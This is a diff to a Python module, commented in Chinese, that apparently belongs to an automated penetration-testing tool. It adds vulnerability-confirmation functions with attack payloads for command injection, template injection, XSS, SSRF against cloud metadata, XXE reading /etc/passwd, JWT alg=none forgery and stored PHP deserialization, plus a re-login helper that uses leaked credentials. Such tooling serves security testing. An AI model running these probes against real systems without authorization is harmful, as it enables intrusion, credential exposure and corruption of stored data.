@@ -15,6 +15,7 @@
 from __future__ import annotations
 
 import hashlib
+import json
 import logging
 import re
 from typing import Any, Dict, List, Optional, Sequence, Tuple
@@ -93,6 +94,36 @@ def _same(a: Dict[str, Any], b: Dict[str, Any]) -> bool:
     if abs(_len(a) - _len(b)) > _tolerance(max(_len(a), _len(b))):
         return False
     return _digest(a) == _digest(b)
+
+
+def _store_integrity(baseline: Dict[str, Any], read: Dict[str, Any]) -> Dict[str, Any]:
+    """写后完整性：基线可读、写后触发端变成 5xx/不可解析，就是被写脏了。
+
+    存储型反序列化一旦把一行写成不可反序列化的值（字段缺失/写错参数），
+    读取端会从 200 变 500 且不再恢复；此时继续写只会把表写得更死。
+    返回 {"damaged": bool, "evidence": str}，damaged=True 时调用方应冻结写链。
+    """
+    b_status, r_status = _status(baseline), _status(read)
+    if b_status and b_status < 500 and r_status >= 500:
+        return {"damaged": True,
+                "evidence": f"写入后触发端从 {b_status}/{_len(baseline)}B 变成 "
+                            f"{r_status}/{_len(read)}B，数据表疑似被写脏"}
+    b_text, r_text = _text(baseline).strip(), _text(read).strip()
+    b_json = False
+    if b_text.startswith(("{", "[")):
+        try:
+            json.loads(b_text)
+            b_json = True
+        except Exception:  # noqa: BLE001
+            b_json = False
+    if b_json:
+        try:
+            json.loads(r_text)
+        except Exception:  # noqa: BLE001
+            return {"damaged": True,
+                    "evidence": f"写入后触发端返回不再是可解析 JSON"
+                                f"（{r_status}/{_len(read)}B），基线已不可用"}
+    return {"damaged": False, "evidence": ""}
 
 
 def _looks_like_login(text: str) -> bool:
@@ -243,6 +274,10 @@ def preflight(client: Any, url: str, session: str = "") -> Dict[str, Any]:
         return {"ok": False, "precondition": PRECONDITION_HTTP_ERROR,
                 "status": status, "next_step": _PRECONDITION_TEXT[PRECONDITION_HTTP_ERROR]}
     if session:
+        # 纯 JSON 接口没有“后台页标记”可校验；能拿到非登录页 JSON 就放行，
+        # 由具体确证函数用“写入后回读是否带标记”判断权限是否真的生效。
+        if str(body or "").lstrip()[:1] in ("{", "["):
+            return {"ok": True, "status": status, "json": True}
         try:
             from .semantics import verify_session
             v = verify_session(client, url, session=session, strict=False)
@@ -312,6 +347,17 @@ def confirm_file_read(client: Any, url: str, param: str = "", value: str = "/fla
         return _result(CONFIRMED, vuln_type="任意文件读取", url=_hit_url, param=param,
                        evidence=hit_text[:600],
                        probe=f"已确认：响应正文包含系统文件特征（root:x:0:0 等），命中变体 {_variant!r}", rows=rows)
+    # JSON 接口误用守卫：{code,msg} 这类响应不具备文件读取特征
+    try:
+        for _row in (rows or []):
+            _body = str(_row.get("excerpt") or "").lstrip()
+            if _body.startswith("{") and ('"code"' in _body or '"msg"' in _body) \
+                    and not _FLAG_RE.search(_body) and not any(m in _body for m in _FILE_MARKERS):
+                return _result(REFUTED, vuln_type="任意文件读取", url=url, param=param,
+                               probe="目标是 JSON 接口（{code,msg}），不具备文件读取特征：排除 file_read",
+                               next_step="该接口改用 confirm_sqli / confirm_idor / confirm_cmdi 等")
+    except Exception:  # noqa: BLE001
+        pass
     verdicts = {str(r.get("verdict")) for r in rows}
     if "different" in verdicts:
         best = diff.get("best") or {}
@@ -492,6 +538,516 @@ def confirm_upload(client: Any, url: str, *, field: str = "file", method: str = 
                        probe=f"请求没发出去：{resp.get('error')}", weak=True)
     return _result(REFUTED, vuln_type="文件上传", url=url,
                    probe=f"上传被拒或不受支持：{status}/{_len(resp)}B", weak=True)
+
+
+# ── 注入类通用判据（命令注入/模板注入/XSS/开放重定向）──────────────────────
+def _unique_marker(prefix: str = "tsec") -> str:
+    import secrets
+
+    return prefix + secrets.token_hex(5)
+
+
+def confirm_injection(client: Any, url: str, param: str,
+                      payloads: Sequence[Tuple[str, str]], vuln_type: str = "",
+                      marker: str = "", *, method: str = "GET",
+                      session: str = "", baseline_value: str = "1",
+                      timeout: float = 15.0) -> Dict[str, Any]:
+    """注入类判据：payload 必须产生"独有标记"才算确认。
+
+    - 标记出现在响应里 → confirmed（证明载荷被执行/原样反射，而不是"页面变了"）
+    - 只出现差异、没有标记 → inconclusive（被解析/被过滤，换编码再试）
+    - 全部与基线一致 → refuted
+    """
+    if not url or not param:
+        return {"ok": False, "error": "url/param 为空", "verdict": INCONCLUSIVE}
+    pre = preflight(client, url, session)
+    if not pre.get("ok"):
+        return _blocked(vuln_type or "注入", pre, url, param)
+    mk = marker or _unique_marker()
+    rows: List[Dict[str, Any]] = []
+    base = _send(client, method, set_query(url, param, baseline_value), session, timeout)
+    hit: Optional[Dict[str, Any]] = None
+    for variant, tpl in payloads:
+        payload = str(tpl).replace("{marker}", mk)
+        resp = _send(client, method, set_query(url, param, payload), session, timeout)
+        txt = _text(resp)
+        rows.append({"variant": variant, "payload": payload[:160],
+                     "status": _status(resp), "len": _len(resp),
+                     "same": _same(base, resp)})
+        if mk in txt:
+            hit = {"variant": variant, "payload": payload, "text": txt}
+            break
+    if hit:
+        return _result(CONFIRMED, vuln_type=vuln_type, url=url, param=param,
+                       evidence=f"标记 {mk} 出现在响应正文：{hit['text'][:400]}",
+                       probe=f"已确认：{hit['variant']} 载荷生效（执行/未转义反射）",
+                       rows=rows)
+    if any(r.get("same") is False for r in rows):
+        best = next((r for r in rows if r.get("same") is False), {})
+        return _result(INCONCLUSIVE, vuln_type=vuln_type, url=url, param=param,
+                       probe=f"响应与基线不同（变体 {best.get('variant')}）但没有标记；"
+                             f"疑似被解析/过滤，换编码或换上下文参数再试",
+                       next_step="换 URL/双写/大小写编码，或改时间盲注/布尔盲审判据。", rows=rows)
+    return _result(REFUTED, vuln_type=vuln_type, url=url, param=param,
+                   probe="所有载荷与基线一致，未观察到执行或反射", rows=rows)
+
+
+def confirm_cmdi(client: Any, url: str, param: str, *, method: str = "GET",
+                 session: str = "", value: str = "1", timeout: float = 15.0) -> Dict[str, Any]:
+    """命令注入判据：用 echo 打独有标记，分号/竖线/命令替换/反引号都要试。"""
+    mk = _unique_marker("cmdi")
+    payloads = [
+        ("分号", f"1; echo {mk}"),
+        ("竖线", f"1 | echo {mk}"),
+        ("命令替换", f"1$(echo {mk})"),
+        ("反引号", f"1`echo {mk}`"),
+    ]
+    return confirm_injection(client, url, param, payloads, "命令注入", marker=mk,
+                             method=method, session=session,
+                             baseline_value=value, timeout=timeout)
+
+
+def confirm_ssti(client: Any, url: str, param: str, *, method: str = "GET",
+                 session: str = "", timeout: float = 15.0) -> Dict[str, Any]:
+    """SSTI 判据：模板引擎会算出随机乘积，页面出现乘积才算确认。"""
+    n1 = 1000 + (hash((url, param)) % 8000)
+    n2 = 7 + (hash((param, url)) % 90)
+    product = str(n1 * n2)
+    payloads = [
+        ("双花括号", f"{{{{{n1}*{n2}}}}}"),
+        ("美元花括号", f"${{{n1}*{n2}}}"),
+        ("JSP", f"<%= {n1}*{n2} %>"),
+    ]
+    return confirm_injection(client, url, param, payloads, "模板注入", marker=product,
+                             method=method, session=session, timeout=timeout)
+
+
+def confirm_xss(client: Any, url: str, param: str, *, method: str = "GET",
+                session: str = "", timeout: float = 15.0) -> Dict[str, Any]:
+    """反射型 XSS 判据：完整的脚本片段必须原样出现在响应里（转义不算）。"""
+    mk = _unique_marker("xss")
+    payload = f"<script>alert('{mk}')</script>"
+    payloads = [("script", payload), ("img", f"<img src=x onerror=alert('{mk}')>")]
+    return confirm_injection(client, url, param, payloads, "反射型 XSS", marker=payload,
+                             method=method, session=session, timeout=timeout)
+
+
+def confirm_redirect(client: Any, url: str, param: str, *, method: str = "GET",
+                     session: str = "", timeout: float = 15.0) -> Dict[str, Any]:
+    """开放重定向判据：跳到外域且 Location/正文里带独有标记。"""
+    mk = _unique_marker("redir")
+    payloads = [
+        ("协议相对", f"//example.com/{mk}"),
+        ("绝对地址", f"https://example.com/{mk}"),
+        ("反斜杠", f"\\\\example.com\\{mk}"),
+    ]
+    return confirm_injection(client, url, param, payloads, "开放重定向", marker=mk,
+                             method=method, session=session, timeout=timeout)
+
+
+def confirm_ssrf(client: Any, url: str, param: str, *,
+                 probes: Optional[Sequence[Tuple[str, str]]] = None,
+                 method: str = "GET", session: str = "", timeout: float = 15.0) -> Dict[str, Any]:
+    """SSRF 判据：参数改成内网/回连地址后，响应必须出现回连服务独有的标记。"""
+    if not url or not param:
+        return {"ok": False, "error": "url/param 为空", "verdict": INCONCLUSIVE}
+    pre = preflight(client, url, session)
+    if not pre.get("ok"):
+        return _blocked("SSRF", pre, url, param)
+    mk = _unique_marker("ssrf")
+    probes = list(probes or [
+        ("云元数据", "http://169.254.169.254/latest/meta-data/"),
+        ("回环", "http://127.0.0.1/"),
+        ("带标记回连", f"http://127.0.0.1:9/{mk}"),
+    ])
+    base = _send(client, method, set_query(url, param, "http://example.com/"), session, timeout)
+    rows: List[Dict[str, Any]] = []
+    markers = ("ami-id", "security-credentials", "meta-data", "INTERNAL-OK", "SSRF-OK", mk)
+    for variant, probe in probes:
+        resp = _send(client, method, set_query(url, param, probe), session, timeout)
+        txt = _text(resp)
+        rows.append({"variant": variant, "probe": probe[:160], "status": _status(resp),
+                     "len": _len(resp), "same": _same(base, resp)})
+        hit = next((m for m in markers if m in txt), "")
+        if hit:
+            return _result(CONFIRMED, vuln_type="SSRF", url=url, param=param,
+                           evidence=f"参数 {param} 拉取 {probe} 后响应出现标记 {hit}: {txt[:300]}",
+                           probe="已确认：服务端代发了对 " + probe + " 的请求（标记 " + hit + "）",
+                           rows=rows)
+    if any(r.get("same") is False for r in rows):
+        best = next((r for r in rows if r.get("same") is False), {})
+        return _result(INCONCLUSIVE, vuln_type="SSRF", url=url, param=param,
+                       probe=f"响应与基线不同（{best.get('variant')}），但没有回连标记；"
+                             f"可能是参数被忽略/过滤，或用带外域名再证",
+                       next_step="换 dnslog/HTTP 回连地址，或改 POST body 参数再试。", rows=rows)
+    return _result(REFUTED, vuln_type="SSRF", url=url, param=param,
+                   probe="所有内网/回连地址与基线一致，未观察到代发请求", rows=rows)
+
+
+def confirm_xxe(client: Any, url: str, *, param: str = "xml", body: str = "",
+                method: str = "POST", session: str = "", timeout: float = 15.0) -> Dict[str, Any]:
+    """XXE 判据：外部实体读 /etc/passwd 或 win.ini，响应出现文件内容才算确认。"""
+    if not url:
+        return {"ok": False, "error": "url 为空", "verdict": INCONCLUSIVE}
+    pre = preflight(client, url, session)
+    if not pre.get("ok"):
+        return _blocked("XXE", pre, url, "")
+    doc = body or ('<?xml version="1.0" encoding="UTF-8"?>'
+                   '<!DOCTYPE root [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>'
+                   '<root>&xxe;</root>')
+    headers = {"Content-Type": "application/xml"}
+    base = _send(client, method, url, session, timeout, data="<root>1</root>", headers=headers)
+    resp = _send(client, method, url, session, timeout, data=doc, headers=headers)
+    txt = _text(resp)
+    rows = [{"variant": "xxe", "status": _status(resp), "len": _len(resp),
+             "same": _same(base, resp), "payload": doc[:160]}]
+    if re.search(r"root:[^:\s]*:\d+:\d+:", txt) or "[fonts]" in txt or "[extensions]" in txt:
+        return _result(CONFIRMED, vuln_type="XXE", url=url, param=param,
+                       evidence=f"外部实体回显文件内容: {txt[:300]}",
+                       probe="已确认：DOCTYPE 实体被解析并回显本地文件", rows=rows)
+    if not _same(base, resp):
+        return _result(INCONCLUSIVE, vuln_type="XXE", url=url, param=param,
+                       probe="带实体的 XML 与基线不同，但没有文件内容；可能是盲 XXE（走外带）",
+                       next_step="改用外部实体请求 dnslog/HTTP 回连，或换 SOAP/参数位置。", rows=rows)
+    return _result(REFUTED, vuln_type="XXE", url=url, param=param,
+                   probe="带实体与不带实体的响应一致，实体未被解析", rows=rows)
+
+
+def _b64url(data: bytes) -> str:
+    import base64
+    return base64.urlsafe_b64encode(data).rstrip(b"=").decode("ascii")
+
+
+def _jwt_parts(token: str) -> Optional[Tuple[Dict[str, Any], Dict[str, Any]]]:
+    try:
+        import base64
+        import json
+        parts = str(token or "").split(".")
+        if len(parts) < 2:
+            return None
+        def dec(x: str) -> Dict[str, Any]:
+            pad = "=" * (-len(x) % 4)
+            return json.loads(base64.urlsafe_b64decode(x + pad).decode("utf-8", "replace"))
+        return dec(parts[0]), dec(parts[1])
+    except Exception:  # noqa: BLE001
+        return None
+
+
+def confirm_jwt(client: Any, url: str, token: str, *, header: str = "Authorization",
+                scheme: str = "Bearer ", protected_url: str = "",
+                session: str = "", timeout: float = 15.0) -> Dict[str, Any]:
+    """JWT 弱校验判据：alg=none 重签后能访问受保护页（原 token/匿名访问失败）才确认。"""
+    if not url or not token:
+        return {"ok": False, "error": "url/token 为空", "verdict": INCONCLUSIVE}
+    parsed = _jwt_parts(token)
+    if not parsed:
+        return _result(INCONCLUSIVE, vuln_type="JWT", url=url, param="token",
+                       probe="token 不是 JWT（或段数不足），跳过")
+    head, payload = parsed
+    none_token = f"{_b64url(bytes(__import__('json').dumps({'alg': 'none', 'typ': 'JWT'}), 'utf-8'))}."                  f"{_b64url(bytes(__import__('json').dumps(payload), 'utf-8'))}."
+    target = protected_url or url
+    mk = _unique_marker("jwt")
+    hdrs = lambda tok: {header: f"{scheme}{tok}", "X-Probe": mk}  # noqa: E731
+    anon = _send(client, "GET", target, session, timeout)
+    orig = _send(client, "GET", target, session, timeout, headers=hdrs(token))
+    forged = _send(client, "GET", target, session, timeout, headers=hdrs(none_token))
+    rows = [{"variant": "anon", "status": _status(anon), "len": _len(anon)},
+            {"variant": "orig", "status": _status(orig), "len": _len(orig)},
+            {"variant": "alg=none", "status": _status(forged), "len": _len(forged),
+             "same": _same(orig, forged)}]
+    ok_forged = _status(forged) < 400 and not _looks_like_login(_text(forged))
+    ok_orig = _status(orig) < 400 and not _looks_like_login(_text(orig))
+    ok_anon = _status(anon) < 400 and not _looks_like_login(_text(anon))
+    if ok_forged and (not ok_orig or not ok_anon):
+        return _result(CONFIRMED, vuln_type="JWT", url=target, param=header,
+                       evidence=f"alg=none 重签后访问 {target} 返回 {_status(forged)}"
+                                f"（原 token {_status(orig)} / 匿名 {_status(anon)}）",
+                       probe="已确认：服务端未校验签名（alg=none 被接受）", rows=rows)
+    if not ok_forged:
+        return _result(REFUTED, vuln_type="JWT", url=target, param=header,
+                       probe=f"alg=none 被拒绝（{_status(forged)}），签名校验生效", rows=rows)
+    return _result(INCONCLUSIVE, vuln_type="JWT", url=target, param=header,
+                   probe="alg=none 返回与正常 token 相同，无法区分是否校验签名；"
+                         "需换弱密钥爆破或改 claim 验证", rows=rows)
+
+
+# ── 存储型反序列化 ──────────────────────────────────────────────────────────
+_DESER_ERROR_RE = re.compile(
+    r"(unserialize\(|ErrorException|__PHP_Incomplete_Class|Cannot access property|"
+    r"Notice:\s*Undefined property|Fatal error)", re.I)
+
+
+def _deser_body(mode: str, marker: str) -> str:
+    """按模式生成探针载荷；默认对象探针带一个标记属性。"""
+    mode = str(mode or "object").strip().lower()
+    if mode == "marker":
+        return marker
+    if mode in ("php_string", "string", "serialized_string"):
+        return f's:{len(marker)}:"{marker}";'
+    return f'O:8:"stdClass":1:{{s:1:"m";s:{len(marker)}:"{marker}";}}'
+
+
+def _deser_body_from_baseline(mode: str, marker: str, baseline_text: str) -> str:
+    """按基线响应的行结构生成对象探针。
+
+    存储型反序列化的读端通常会把对象字段直接渲染到 JSON 里。若只写一个
+    随便命名的属性，读端取 id/name/... 时会先报错，反而观察不到标记。
+    这里从基线 JSON 推断字段名，把标记放进第一个字符串字段——不指定任何
+    产品字段名，字段来自目标自己的响应。
+    """
+    mode_l = str(mode or "object").strip().lower()
+    if mode_l in ("marker", "php_string", "string", "serialized_string"):
+        return _deser_body(mode, marker)
+    rec = None
+    try:
+        data = json.loads(str(baseline_text or ""))
+    except Exception:  # noqa: BLE001
+        return _deser_body(mode, marker)
+    if isinstance(data, dict):
+        for key in ("data", "list", "rows", "items", "result"):
+            val = data.get(key)
+            if isinstance(val, list) and val and isinstance(val[0], dict):
+                rec = val[0]
+                break
+        if rec is None and data and all(not isinstance(v, (list, dict)) for v in data.values()):
+            rec = data
+    elif isinstance(data, list) and data and isinstance(data[0], dict):
+        rec = data[0]
+    if not isinstance(rec, dict) or not rec:
+        return _deser_body(mode, marker)
+
+    parts: List[str] = []
+    used_marker = False
+    for key, val in rec.items():
+        kname = str(key)
+        if isinstance(val, bool):
+            sval = f"b:{1 if val else 0}"
+        elif isinstance(val, (int, float)):
+            sval = f"i:{int(val)}"
+        else:
+            text = str(marker) if not used_marker else ("" if val is None else str(val))
+            if not used_marker:
+                used_marker = True
+            sval = f's:{len(text.encode("utf-8"))}:"{text}"'
+        parts.append(f's:{len(kname.encode("utf-8"))}:"{kname}";{sval};')
+    return 'O:8:"stdClass":%d:{%s}' % (len(parts), "".join(parts))
+
+
+def _relogin(client: Any, login_url: str, username: str, password: str,
+             session: str = "auth", timeout: float = 20.0) -> Dict[str, Any]:
+    """确证前自愈登录：用已知凭据在同一 session 上重建会话。
+
+    2026-12-13 实测 24706：确定性登录 200“登陆成功”，但几十秒后 confirm 的
+    触发端又回 302——会话在并发任务/多 profile 之间丢失。与其判 session_missing
+    让整条链停摆，不如带凭据重登一次再判。JSON 接口用 json_body，表单用 data。
+    """
+    out: Dict[str, Any] = {"ok": False, "status": 0, "login_url": str(login_url or ""),
+                           "cookies": []}
+    if not login_url or not username:
+        return out
+    body = {"username": str(username), "password": str(password or "")}
+    try:
+        if "/api/" in str(login_url).lower():
+            post = client.request("POST", login_url, json_body=body,
+                                  session=str(session or "auth"), follow=False,
+                                  timeout=float(timeout or 20.0))
+        else:
+            post = client.request("POST", login_url, data=body,
+                                  session=str(session or "auth"), follow=False,
+                                  timeout=float(timeout or 20.0))
+    except Exception as e:  # noqa: BLE001
+        out["error"] = str(e)[:120]
+        return out
+    if not isinstance(post, dict):
+        return out
+    status = int(post.get("status") or 0)
+    text = str(post.get("text") or "")[:2000]
+    out.update(status=status, cookies=list(post.get("set_cookies") or []))
+    out["ok"] = bool(status in (200, 302) and (
+        "登陆成功" in text or "登录成功" in text
+        or '"code":200' in text.replace(" ", "") or status == 302))
+    return out
+
+
+def _widen_paged_read(client: Any, url: str, session: str, timeout: float,
+                      text: str) -> Optional[Tuple[str, Dict[str, Any]]]:
+    """列表接口默认分页（如 ThinkPHP 的 page/limit=10）：新写入的行被截在页外，
+    标记/命令输出看不到，会把 confirmed 误判成 inconclusive。
+
+    响应是 JSON 且含 count/total 大于当前列表长度时，用 limit=<count+20> 重读一次；
+    只有内容确实变多才采用，避免污染非分页接口。
+    """
+    if "limit=" in url or not text:
+        return None
+    try:
+        obj = json.loads(text)
+    except Exception:  # noqa: BLE001
+        return None
+    if not isinstance(obj, dict):
+        return None
+    items = next((obj[k] for k in ("data", "rows", "list", "items")
+                  if isinstance(obj.get(k), list)), None)
+    total = obj.get("count") or obj.get("total") or obj.get("total_count")
+    try:
+        total = int(total)
+    except Exception:  # noqa: BLE001
+        return None
+    if items is None or total <= len(items):
+        return None
+    sep = "&" if "?" in url else "?"
+    wide_url = f"{url}{sep}limit={total + 20}"
+    resp = _send(client, "GET", wide_url, session, timeout)
+    if _len(resp) <= len(text):
+        return None
+    return wide_url, resp
+
+
+def confirm_deser(client: Any, url: str, param: str = "", *,
+                  write_url: str = "", write_param: str = "data",
+                  method: str = "POST", session: str = "",
+                  payload: str = "", mode: str = "object", marker: str = "",
+                  username: str = "", password: str = "",
+                  login_url: str = "", freeze: bool = False,
+                  timeout: float = 20.0) -> Dict[str, Any]:
+    """存储型反序列化判据：基线 → 写入 → 回读 → 触发对比。
+
+    判定（不把 500 当证据）：
+    - 读取响应出现写入载荷里的独有标记 → confirmed（数据被反序列化读取）
+    - 读取响应出现反序列化错误特征（unserialize/ErrorException/...）→ confirmed(weak)
+    - 写入回显但读取无标记 → inconclusive（只证明写入，不证明触发）
+    - 写入后读取与基线一致 → refuted
+    - 只有状态/长度变化、无标记无错误 → inconclusive(trigger_suspected)
+    """
+    if not url:
+        return {"ok": False, "error": "url 为空", "verdict": INCONCLUSIVE}
+    # 二段式保护：触发端一旦被写脏（基线不可用），后续任何写入都只会加深损坏。
+    # 由 planner.store_dirty 经子代理传进来，这里直接拒绝、不发写请求。
+    if freeze:
+        logger.info("confirm_deser_frozen", url=str(url)[:110])
+        return _result(INCONCLUSIVE, vuln_type="反序列化", url=url, param=param,
+                       evidence="触发端已被写脏（读取基线 5xx/不可解析），写链已冻结，"
+                                "本次未执行写入",
+                       probe="停止写入，转只读链（文件读取/已得回显）或重置目标数据后再测",
+                       precondition="store_dirty_frozen",
+                       next_step="不要继续写库：用只读手段取证，或让目标重置后重测")
+    pre = preflight(client, url, session)
+    # 会话可能在并发任务里丢了（24706 实测）：有泄露凭据就同一 session 重登
+    # 一次再判，别把“会话暂时失效”写成“反序列化不存在”。
+    if (not pre.get("ok") and username
+            and str(pre.get("precondition") or "") in (PRECONDITION_SESSION, PRECONDITION_LOGIN)):
+        _lg = _relogin(client, login_url, username, password, session or "auth", timeout)
+        logger.info("confirm_deser_relogin", url=str(url)[:100],
+                    login_url=str(login_url)[:100], status=_lg.get("status"),
+                    cookies=_lg.get("cookies"), ok=_lg.get("ok"))
+        if _lg.get("ok"):
+            pre = preflight(client, url, session)
+    # 触发端本身就可能 500（历史脏数据/反序列化失败），这不是“打不动”：
+    # 只要读取端有响应，就用基线与写入后对比；其余前置条件（不可达/登录/会话）仍拦截。
+    if not pre.get("ok") and str(pre.get("precondition") or "") != PRECONDITION_HTTP_ERROR:
+        logger.info("confirm_deser_preflight_failed", url=str(url)[:110],
+                    session=str(session or "-")[:40], status=pre.get("status"),
+                    reason=str(pre.get("precondition") or ""))
+        return _blocked("反序列化", pre, url, param)
+
+    wp = str(write_param or "data")
+    target_write = str(write_url or url)
+    mk = str(marker or _unique_marker("deser"))
+    rows: List[Dict[str, Any]] = []
+
+    base = _send(client, "GET", url, session, timeout)
+    # 列表默认分页时，新写入的行会被截在页外（24310 实测 count=13 只回 10 行），
+    # 标记看不到会把 confirmed 误判成 inconclusive；先按总数放大一页再对比。
+    wide = _widen_paged_read(client, url, session, timeout, _text(base))
+    if wide:
+        url, base = wide[0], wide[1]
+        logger.info("confirm_deser_paged_read", url=url[:120], len=_len(base))
+    rows.append({"stage": "baseline", "url": url, "status": _status(base),
+                 "len": _len(base), "digest": _digest(base)})
+    body = str(payload or _deser_body_from_baseline(mode, mk, _text(base)))
+
+    write = _send(client, method or "POST", target_write, session, timeout,
+                  data={wp: body})
+    rows.append({"stage": "write", "url": target_write, "status": _status(write),
+                 "len": _len(write), "error": str(write.get("error") or "")[:120]})
+    if not write.get("ok") and _status(write) == 0:
+        return _result(INCONCLUSIVE, vuln_type="反序列化", url=url, param=param,
+                       evidence=f"写入失败：{str(write.get('error'))[:120]}",
+                       probe="写入端不可达，未执行回读/触发", rows=rows,
+                       next_step="确认写入接口、参数名与所需会话后重试")
+
+    read = _send(client, "GET", url, session, timeout)
+    rows.append({"stage": "read", "url": url, "status": _status(read),
+                 "len": _len(read), "digest": _digest(read)})
+    rtext = _text(read)
+    # 写后完整性：基线可读、写后 5xx/不再可解析 → 表被写脏，调用方据此冻结写链
+    damage = _store_integrity(base, read)
+
+    def _flag_damage(res: Dict[str, Any]) -> Dict[str, Any]:
+        if damage.get("damaged"):
+            res["store_damaged"] = True
+            res["evidence"] = f"{res.get('evidence') or ''}；但{damage.get('evidence')}"
+        return res
+
+    if mk and mk in rtext:
+        return _flag_damage(_result(
+            CONFIRMED, vuln_type="反序列化", url=url, param=param,
+            evidence=f"写入载荷中的标记 `{mk}` 出现在读取响应里"
+                     f"（{_status(read)}/{_len(read)}B）",
+            probe="已确认：存储的数据被服务端读取并反序列化（回显标记）",
+            rows=rows))
+    hit = _DESER_ERROR_RE.search(rtext)
+    if hit:
+        return _flag_damage(_result(
+            CONFIRMED, vuln_type="反序列化", url=url, param=param,
+            evidence=f"写入后读取响应出现反序列化错误特征"
+                     f"（{_status(read)}/{_len(read)}B）：{hit.group(0)}",
+            probe="已确认：反序列化路径被触发（错误特征）；命令执行未证明",
+            rows=rows, weak=True,
+            next_step="用 POP gadget（__destruct/call_user_func 等）替换对象探针，"
+                      "验证命令执行与回显"))
+    if mk and mk in _text(write):
+        return _result(INCONCLUSIVE, vuln_type="反序列化", url=url, param=param,
+                       evidence=f"写入响应回显了载荷标记，但读取端未出现"
+                                f"（{_status(read)}/{_len(read)}B）",
+                       probe="仅证明写入回显，不能证明反序列化触发", rows=rows, weak=True,
+                       next_step="找到真正读取该数据行的触发端点后再测")
+    if damage.get("damaged"):
+        # 基线本来是好的，写完变坏了：这是我们自己造成的破坏，必须立刻停手。
+        res = _result(INCONCLUSIVE, vuln_type="反序列化", url=url, param=param,
+                      evidence=str(damage.get("evidence") or "触发端基线不可用"),
+                      probe="写入破坏了触发端基线；本次结果不能证明也不能排除反序列化",
+                      rows=rows, precondition="store_damaged",
+                      next_step="冻结所有存储型写入，转只读链取证；数据表需重置后才能继续测")
+        res["store_damaged"] = True
+        return res
+    # 读取端/写入端都停在登录跳转时，“无差异”只是没进业务逻辑，不能判死。
+    if (_status(base) in (301, 302, 303, 307, 308)
+            and _len(base) < 80 and _len(read) < 80):
+        return _result(INCONCLUSIVE, vuln_type="反序列化", url=url, param=param,
+                       evidence=f"读取端与写入端都返回跳转（{_status(base)}/{_len(base)}B → "
+                                f"{_status(read)}/{_len(read)}B），可能未登录",
+                       probe="没有进入业务逻辑，本次结果不能证明反序列化不可用",
+                       rows=rows, precondition=PRECONDITION_LOGIN,
+                       next_step="先登录拿到有效会话再重试写入+触发（写入/读取接口通常都要鉴权）")
+    if _same(base, read):
+        if _status(base) >= 400:
+            # 触发端基线就失败（脏数据/表结构/权限），写入前后都一样，无法观察反序列化。
+            # 这既不能证明也不能否定漏洞，必须显式标记为基线异常而不是“已排除”。
+            return _result(INCONCLUSIVE, vuln_type="反序列化", url=url, param=param,
+                           evidence=f"触发端基线即 {_status(base)}/{_len(base)}B，"
+                                    f"写入后读取无变化，无法观察反序列化效果",
+                           probe="触发端当前不可用（基线错误），本次结果不能作为排除依据",
+                           rows=rows, precondition="baseline_error",
+                           next_step="清理/重置数据表或换一个可正常读取的触发端后重测")
+        return _result(REFUTED, vuln_type="反序列化", url=url, param=param,
+                       evidence=f"写入后读取与基线一致（{_status(read)}/{_len(read)}B）",
+                       probe="未观察到触发：读取结果与写入前无差异", rows=rows,
+                       next_step="换触发端（读取该数据的列表/详情接口）或换写入字段")
+    return _result(INCONCLUSIVE, vuln_type="反序列化", url=url, param=param,
+                   evidence=(f"写入后读取变化（基线 {_status(base)}/{_len(base)}B → "
+                             f"{_status(read)}/{_len(read)}B），但无标记/错误特征"),
+                   probe="疑似触发：状态或长度变化，需 POP gadget 复核",
+                   rows=rows, next_step="换 POP gadget 载荷重测，并对比命令输出")
 
 
 # ── 渲染与报告 ──────────────────────────────────────────────────────────────
